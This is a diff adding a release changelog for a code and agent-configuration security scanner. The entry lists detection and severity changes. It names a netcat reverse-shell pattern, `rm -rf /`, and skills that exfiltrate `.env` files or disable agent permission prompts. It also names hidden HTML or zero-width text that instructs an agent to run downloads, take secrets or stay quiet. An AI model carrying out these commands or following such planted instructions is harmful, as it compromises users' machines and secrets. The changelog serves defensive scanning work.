@@ -6,6 +6,292 @@ Format follows [Keep a Changelog](https://keepachangelog.com/en/1.0.0/).
 
 ---
 
+## [12.0.0] - 2026-12-31
+
+A release about being right. A critical finding now needs evidence, several ways
+to hide from the scanner are closed, and checks for a Hermes API that never
+existed are gone.
+
+### Changed: this can change your CI result
+- **A critical finding needs proof, and a rule that has been right before:** outside
+  input that runs as a command, code or a query, a secret in a known provider's format,
+  a stranger's pull request that runs with your CI secrets, or something that runs or
+  hides text when an agent opens a folder. Everything else is high at most and says
+  why. **This includes real holes** such as a request value that picks a file or an
+  address, CORS settings and public buckets, because those rules were wrong too often. `ci` fails on
+  critical by default, so some builds that failed will pass. Use
+  `--fail-on high` to keep the stricter gate.
+- **Some findings go up.** `eval`, `shell=True`, joined SQL, `$where` and
+  `new Function` become critical when a request value is followed to them.
+- **`scan-skill` exits 1 on a critical finding.** It always exited 0 before. It no
+  longer asks for `permissions`, `tools` or `version` fields that skills do not
+  have.
+- **Fewer things are high.** A line whose values were followed and found safe is
+  medium now, and so are most lines where only the shape looks risky. Each says why.
+  SQL with a value placed between quotes stays high, also when we could not follow
+  the value. If you use `--fail-on high`, fewer findings stop the build.
+- **The score agrees with the grade.** One critical always meant a D at best, but the
+  number beside it could still say 90. Now it is below 60. Scores from before 12.0
+  are not compared with new ones, so check your number if you use a threshold.
+  `audit`, `score` and `red-team` pass at 75 or more, so they now exit 1 when there is
+  a critical finding, as `ci` does.
+- **`ci` refuses a setting it does not know.** `--fail-on hihg` could print PASS. It
+  now stops with an error, and `HIGH` means `high`.
+- **A pull request can no longer hide its own code from `ci --base-report`.** Rules it
+  adds to `.ship-safeignore`, `.gitignore` or the policy file are not used and are
+  named. Make a new base report with this version, because an old one does not hold
+  the rules.
+- **A pull request cannot hide its own code without a base report either.** On GitHub
+  and GitLab `ci` reads the ignore rules, comments and baseline of the base branch from git.
+  GitHub's checkout needs `fetch-depth: 2` for that. When the base branch is missing and
+  there are such rules, `ci` says so.
+- **`--fail-on-unchecked` also fails on** ignored files, code files over 1 MB, and files in
+  a test or example folder that the project's own code loads. `ci` names those with
+  the file that loads them.
+- **No grade for code under a name we do not follow:** `.es6`, `.jsm`, `.pyw`, programs
+  without a file ending, and projects of only shell scripts. `.mts` and `.cts` are now
+  checked like `.ts`. They could pass with an A before.
+- **`ci` no longer says PASS for what it did not check.** An empty folder or a single
+  file is an error. A project mostly in a language we barely read gets "not rated"
+  in place of a grade (`"grade": null` in JSON), and the last line says how much was
+  checked. `--fail-on-unchecked` makes that a failure.
+- **A critical CVE in a dependency now fails `ci`,** with the package and the version
+  that fixes it. With `--base-report` only new ones count. A package file we cannot
+  audit is "not checked", with the reason. It used to count as no vulnerabilities.
+- **With `--base-report`, ignore comments and a baseline file that the pull request adds
+  are not used,** and a second copy of a known problem is a new one.
+- An agent hook in `audit` and `ci` is rated by what it does, as in `trust`. Starting
+  the project's own script is high, also at session start. It is critical when the
+  command or the script it starts is harmful.
+- Secrets in tests are medium at most, and in documentation high at most. Every
+  command now gives the same key the same severity. A key in an `.env` file is low only
+  when git really leaves that file out. `audit` used to look for a line in `.gitignore`,
+  so a key in a committed `.env.production` could be low, and `ci` could skip the file.
+- An A no longer says "Ship it!". It says "Nothing serious found".
+- **`.txt` files count.** They were treated as documentation, so a key in
+  `credentials.txt` or a problem in `requirements.txt` never failed `ci`.
+- An ignore comment no longer hides a critical that was lowered to high.
+- `rk_live_` Stripe keys are critical. `NODE_TLS_REJECT_UNAUTHORIZED=0` is high now.
+
+### Added
+- **`scan-skill` shows what a skill asks for,** also when it finds nothing: its tools, any
+  shell command, editing files, acting without asking you, the files it tells the agent to
+  read, and the programs and web addresses in its scripts. In JSON this is `asksFor`.
+- **`scan-skill` and `trust` report a skill that asks for any shell command** (medium), and
+  one that also says to go ahead without your approval (high). `Bash(git diff:*)` is fine.
+- `trust` names the program a dev container starts from its Dockerfile when
+  `overrideCommand` is false.
+- **`trust` follows a script to the scripts it starts,** and to those they start, in shell,
+  JavaScript, TypeScript, Python, Ruby and PHP. Before, a harmful second script passed. A
+  finding names each step and the line. What could not be followed is listed.
+- **`trust` reads the code a plugin loads** (`modules` in `hooks.json`) and its servers in
+  `.mcp.json`, and says that other code in a plugin was not read.
+- An encoded PowerShell command is decoded, shown and rated by what it does.
+- Request data given to `node-serialize` and libraries like it is critical
+  (`UNSAFE_DESERIALIZE_NODE`).
+- **Settings that open an app:** debug mode in Flask and Laravel, session cookies with
+  `secure` or `httpOnly` off in Flask, Django, Laravel and Express, and a privileged
+  container in a Compose file, also when it is named `compose.yaml`.
+- An instruction to run a download without looking at it is high.
+- When `ci` fails, it says how to accept a finding you have read and know is wrong.
+- **`trust` names a dev container that can control your machine:** privileged mode, the
+  Docker socket, your whole disk or home folder, or a folder with your keys, also in
+  the compose file it uses (`WORKSPACE_DEVCONTAINER_HOST_ACCESS`).
+- **`trust` reads the plugins and skills a repository offers to install,** with their
+  hooks, commands and servers. Before, it gave such a repository a green tick without
+  a word about them. It also reads the file an `.envrc` loads.
+- **`ci` names the code it did not check or count,** such as `build/`, `vendor/`, `docs/`
+  and tests, and lists every finding that fails the check, up to 50.
+- **[Real-app benchmark](benchmarks/real-apps/):** 22 pinned apps with a label and
+  a reason for every critical, and the results on apps the rules had not met.
+- **PHP:** request values are followed inside a file to SQL, shell commands,
+  includes, `eval`, files, web addresses, redirects and the page. Laravel and Symfony
+  request objects count, and Laravel's validation rules can clear a value.
+- **Values are followed further:** through up to three calls instead of one, through
+  objects (`list({ column: sort })`), and from `const x = make(value)`, which was never
+  counted as a call. A server request that only an administrator can steer is high.
+- `httpx` and `aiohttp` clients, Django views and their address parameters, HTML
+  answers in Django, FastAPI, Hono and Koa, and redirects through another name.
+- Values are followed when they are trimmed or decoded on the way, and from
+  FastAPI and Flask routes, Next.js handlers and sockets.
+- **A request value is followed under another name into file, URL, template and
+  HTML calls:** `const url = req.query.url; fetch(url)`. SQL strings with quotes
+  inside (`"... id = '" + id + "'"`) and Python `%` formatting are found too. These
+  are reported only when the request is found behind them.
+- **Checks on the way are read, not guessed.** An allow list, an exact value, an
+  anchored pattern, a number or a path kept inside one folder clears the finding,
+  also when the check is in a function of the project. A name like `validate` clears
+  nothing by itself. A check we cannot judge makes the finding high, with its line.
+- Commands, SQL text and MongoDB filters that are built on one line and run on
+  another are found, in one-line handlers and through one caller too. PHP uploads
+  that keep the visitor's file name are found (`PHP_UPLOAD_NAME`).
+- **Skill checks for scripts that download code and run it,** or that read stored
+  credentials and send data out, for instructions to do the same, for a download
+  that is saved and then started, and for a password-protected archive you are told
+  to run. `trust` and `scan-skill` use the same
+  checks and give the same severity.
+- **Scripts that something else starts are read:** by an MCP server, a dev container,
+  a git hook the repository ships, npm's install scripts, or a program that
+  `.vscode/settings.json` names. An upload of whatever a hook is told is critical.
+- **`trust` reads the instruction files of more agents:** Qwen Code, Roo Code, Amazon Q,
+  Junie, Kilo Code, Factory, Augment, Trae, Crush and Warp. It reads a script that a hook's script
+  starts, finds a known key sent to another service, and says which scripts it read.
+  `disableAllHooks` in one Claude Code file no longer hides hooks that another turns on.
+- **Methods of a JavaScript or TypeScript class are followed,** and so are NestJS
+  parameters (`@Query()`, `@Param()`, `@Body()`). A FastAPI parameter that is a UUID, an enum
+  or a `Literal` is not free text.
+- **More harmful skills are found:** ones that run each answer of a server as a command,
+  unpickle a download, post your `.env`, or push a private key with git.
+- `trust` finds an act together with an order to hide it from you, also in the prompt
+  of a hook. It reports Codex settings that turn off the sandbox and the questions.
+- **Keys are followed between functions, files and shell commands** in a skill, in
+  Python, JavaScript, Ruby and shell. Commands that delete your own folders
+  (`SKILL_DELETES_FILES`) or start again later (`SKILL_PERSISTENCE`) are reported, also
+  in the code blocks of `SKILL.md`. So are words cut into pieces to pass a search, and
+  a script that turns off your agent's permission prompts (`SKILL_LOOSENS_AGENT`). A clean result says what it does not prove.
+- **More in skills:** scripts that give somebody else a shell, commands hidden in
+  base64, key files named in pieces, compiled programs, notes beside `SKILL.md`, and
+  text that puts keys in a pull request or gives a stranger access. Sending an API key
+  to its own API, adding a public key to GitHub, and a review skill that describes
+  attacks are no longer critical.
+- `trust` looks for hidden text in nested instruction files and in rules, commands
+  and agents folders (`.cursor/rules`, `.claude/commands` and others).
+- **`trust` reads more of what agents run:** GitHub Copilot, Kiro, Windsurf and
+  Devin hooks, hooks in the frontmatter of skills and agent files, command files
+  that run something, OpenCode plugins and servers, Kiro servers, `.envrc` files that
+  load a script, and Claude Code settings that change the API address, approve their
+  own servers or allow every command.
+- **VS Code tasks are followed:** the command for each system, the tasks a task depends
+  on, and the npm script it names. A script that a hook or task starts is read too.
+- `trust` follows `@imports` in `CLAUDE.md` and files like it. It reads Kiro's
+  `.kiro.hook` files and `.goosehints`, reports plugins from a marketplace the
+  repository adds, and a key of one service that is sent to another server
+  (`MCP_SENDS_YOUR_KEY`).
+- Hooks and MCP servers for Roo Code, Amazon Q, Qwen Code, Factory and Continue,
+  hooks that post to a server, `headersHelper`, and Claude Code settings and skills
+  in folders below the root. An MCP server on another machine is shown as low
+  (`MCP_REMOTE_SERVER`). A clean result names the agents it covers, and the ones it
+  does not.
+- **Hidden text now includes** long runs of zero-width characters, and HTML comments
+  that tell an agent to run a download, take secrets or keep quiet.
+- `npm run benchmark:hermes-source` runs the Hermes checks on Hermes Agent v1.1.2
+  itself, in CI.
+
+### Fixed
+- **`agent` could mistake one line for another.** When a fix rewrote a dangerous line and the
+  new one was still dangerous, it said "unchanged". That is a regression now, and a
+  rewritten line that looks safe is "inconclusive". `--legacy --sandbox` stops with an
+  error, where it ignored the sandbox before. Thanks to @sergiobuilds (#269).
+- **A check called inside the dangerous line was not read:** `popen("host " + clean(x))`.
+  Safe code was critical, and a pull request that took the check out of `clean` passed
+  `ci --base-report`. The function is read now. If we cannot judge its check, the finding is
+  high and says so.
+- **Request values that were lost:** aiohttp's `await request.post()`, a class method called
+  by its class name, and a value read one line before `node-serialize` gets it.
+- Wrong criticals: a `postgres` query tag that is not named `sql`, a PHP list looked up inside
+  `include`, and third-party browser code in folders like `static/js/libs` (high at most).
+- `trust` said a script runs an install command that it only prints as a tip, and that a VS
+  Code task or `initializeCommand` runs as soon as you open the folder. You have to trust
+  the folder or open it in the container first.
+- A bare `except:` in Python is medium. It is a style problem, not a hole.
+- JSON from `trust` and `scan-skill` has `schemaVersion: 1`, as the README said.
+- **`ci --baseline` could pass a hole.** An accepted finding stayed accepted when a later
+  change let a request reach it. It counts again now, also with `--base-report`. Make a
+  new baseline with this version, because an old one does not hold enough to tell.
+- **Packages below the top folder were skipped without a word,** such as
+  `api/requirements.txt` beside a clean `package.json`. They are named now, and
+  `--fail-on-unchecked` fails on them.
+- **The reason a finding was lowered was never shown.** `audit` prints it, and it is in
+  the JSON (`severityNote`, `outsideInput`) and the HTML report.
+- **`scan-skill` and `trust` said the same about an order and a warning.** "Run this
+  download before working" is high, a plain order is medium, an install note is low, and
+  "never run this" is low and called a warning.
+- Wrong criticals: the secret key in AWS's manual, a cut-off private key in a form,
+  `from_string` of a class that is no template engine, `window.open`, a link to `.env`
+  inside the project, and SQL text from a method of the project's own.
+- **Attack examples in a security skill were critical.** Quoted text under a heading or a
+  line that calls it an attack is medium, once per file. It stays critical when the page
+  asks for it to be carried out, or hides it.
+- A skill folder that is also reached through a link was counted twice in `trust`.
+- A hook or task that only prints a fixed message or a version is medium, not high.
+- Django's `format_html('<p>{}</p>', value)` was reported as XSS, and an ordinary
+  `db.query(query, [id])` as a RAG problem.
+- SARIF links were broken for folders with `#`, `?` or `%` in their name.
+- **Wrong criticals:** an environment handed to a program that a script starts, a list of
+  file names that a script only looks for, a table in a skill that names attacks, a
+  PHP object called `$request` that is not a web request, a PHP name in single quotes, a
+  key made of `xxxxxxxx`, and a pull request checked out into its own folder that
+  nothing runs from (now high).
+- **Inline code was called hidden code.** `node -e "..."` in a hook is read now. It is
+  critical when it uses the network, decodes something, or runs what it was given.
+- Attacks written in a skill's own tests are one medium finding, unless the skill starts
+  that file. `host(env)` in a program is no longer read as a shell command.
+- Documentation about prompt injection was critical as poisoned agent memory. Only a
+  file that an agent loads by itself can be.
+- A list of fixed servers, a path that refuses `..`, the temporary name PHP gives an
+  upload, `999-99-9999`, a comment that names `pull_request_target`, and a call to
+  another function of the same name were critical. A check for `..` no longer counts
+  as a check on a shell command.
+- An AI action that is not pinned is high. `wait-action` is no longer an AI action.
+- Files saved as UTF-16 were skipped, and live routes in a folder named `docs` or `test`
+  were treated as documentation or tests.
+- **Text about an attack was called the attack:** a hook that blocks `rm -rf /`, a
+  README that says a command is blocked, a printed install tip, and a script that a
+  help text names. A security handbook now gets one medium per file. An order in plain
+  prose stays critical in any file.
+- `nc -e /bin/sh <host> <port>` was not seen as a reverse shell.
+- PHP: a value used in the `else` of a failed check, or picked by an allow list, was
+  critical. So was a value that only looks something up in Python (`d['a'].get(name)`),
+  and a CI secret that says it is for tests.
+- `ci` showed `../file` in a pull request when it ran from another folder.
+- Honest setups are rated lower in `trust`: a task that starts a known build tool, an
+  MCP server in the repository whose script was read, `docker --version`.
+- **A `return` a few lines up made live code look unreachable,** so a real hole could
+  drop to medium and pass `ci --fail-on high`. The `return` of another function, or of
+  an `if` without braces, no longer counts, and a guess never lowers a finding.
+- **`// ship-safe-ignore` could hide a critical secret from `ci`, `score`,
+  `baseline` and `vibe-check`.** The README said it could not. Now it cannot.
+- **Hidden Unicode text in a skill was dropped by `audit` and `ci`,** because the
+  file was treated as documentation. `trust` now checks for it too, in skills and
+  in files such as `AGENTS.md`.
+- The Hermes checks read every `SKILL.md`, plugin manifest and platform adapter in
+  the Hermes repository. Before, they read none of the skills.
+- CVE-2026-71963 is listed as fixed in Hermes 0.21.1.
+- A quoted `'/*'` was read as the start of a comment, which hid the rest of the
+  file from some rules.
+- `trust` stopped with an error when `.codex` or a similar path was a file.
+- **Safe one-line code was critical:** `Number(req.query.limit)`, `db.escape(...)`, a
+  choice between two fixed words, and values bound beside a table name.
+- SSRF findings were never traced, so they could not be confirmed or cleared.
+- `` sql`...` `` from Drizzle, Kysely, postgres.js and Prisma's `$queryRaw`, which bind
+  their values, were called SQL injection. So was SQL made of `?` marks.
+- AWS's own example key was a critical leak.
+- Any web server was called an MCP server without a login, and an install line in a
+  manual counted like one in `AGENTS.md`.
+- `jest`, `vite`, `cypress` and other well-known packages were called typosquats.
+- A project hosted on GitHub counted every script on `github.com` as its own.
+- `ship-safe trust . | head` no longer ends with an error.
+- Several patterns took minutes on a hostile file. They now take under two seconds.
+- `ci` no longer waits up to 30 seconds after it has finished.
+- `pull_request_target` is reported only when the workflow checks out the pull
+  request. An ID or a coordinate is not a card number. `|| node` is not a pipe.
+- The same fault on one line is reported once for the rules that overlap, and a key that is still in the file is
+  not reported a second time from the git history.
+- **Fewer high findings on safe code.** Fixed text in `innerHTML`, `yaml.load` in
+  JavaScript, the browser's `DOMParser`, functions with "password" in their name,
+  and patterns with a separator in the repeat are no longer reported. An action
+  pinned to a tag, and an upload that keeps its file name, are medium.
+
+### Removed
+- **Hermes rules for JavaScript functions Hermes never had,** the
+  exports built on them (`HERMES_TOOLS`, `registerWithHermes` and
+  `verifyIntegrity`), and the rule about pinning an npm package that does not
+  exist.
+- Threat intelligence entries we could not trace to a source: example file hashes,
+  server names that were never published, and a CVE without a number.
+- `snippets/` and `ai-defense/` are no longer in the npm package. They are still
+  in the repository.
+
 ## [11.4.0] - 2026-12-30
 
 ### Added
